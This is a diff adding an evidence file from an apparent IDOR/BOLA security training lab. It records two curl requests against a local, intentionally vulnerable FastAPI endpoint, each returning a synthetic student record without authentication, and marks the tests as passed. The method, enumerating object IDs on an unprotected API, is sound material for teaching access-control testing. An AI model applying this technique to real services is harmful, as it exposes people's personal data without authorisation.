@@ -1,0 +1,58 @@
+
+TASK 1 - BLACK-BOX RECONNAISSANCE EVIDENCE
+
+Project: IDOR/BOLA Security Testing Lab
+Environment: Local FastAPI application
+Target: http://127.0.0.1:8000
+Endpoint: /api/demo/students/101
+HTTP Method: GET
+
+TEST DESCRIPTION:
+The dashboard request was inspected using Chrome DevTools Network tab.
+The API request was copied as cURL and reproduced independently using PowerShell.
+
+AUTHENTICATION:
+Authorization header: Not provided
+Session cookie: Not provided
+
+COMMAND:
+curl.exe -i "http://127.0.0.1:8000/api/demo/students/101"
+
+RESULT:
+HTTP/1.1 200 OK
+content-type: application/json
+
+{"id":101,"name":"Student A","email":"studenta@example.test"}
+
+SECURITY OBSERVATION:
+The API returned synthetic student information without requiring authentication.
+
+CONCLUSION:
+Unauthenticated data exposure was successfully reproduced in the intentionally vulnerable local training application.
+
+NOTE:
+This is a controlled educational demonstration using synthetic data.
+No external production application was tested.
+
+--------------------------------------------------
+
+SECOND TEST - STUDENT B
+
+COMMAND:
+curl.exe -i "http://127.0.0.1:8000/api/demo/students/104"
+
+RESULT:
+HTTP/1.1 200 OK
+content-type: application/json
+
+{"id":104,"name":"Student B","email":"studentb@example.test"}
+
+AUTHORIZATION:
+No authentication token provided.
+No session cookie provided.
+
+OBSERVATION:
+The API returned Student B's synthetic information without authentication.
+
+STATUS:
+PASSED - Unauthenticated access reproduced.
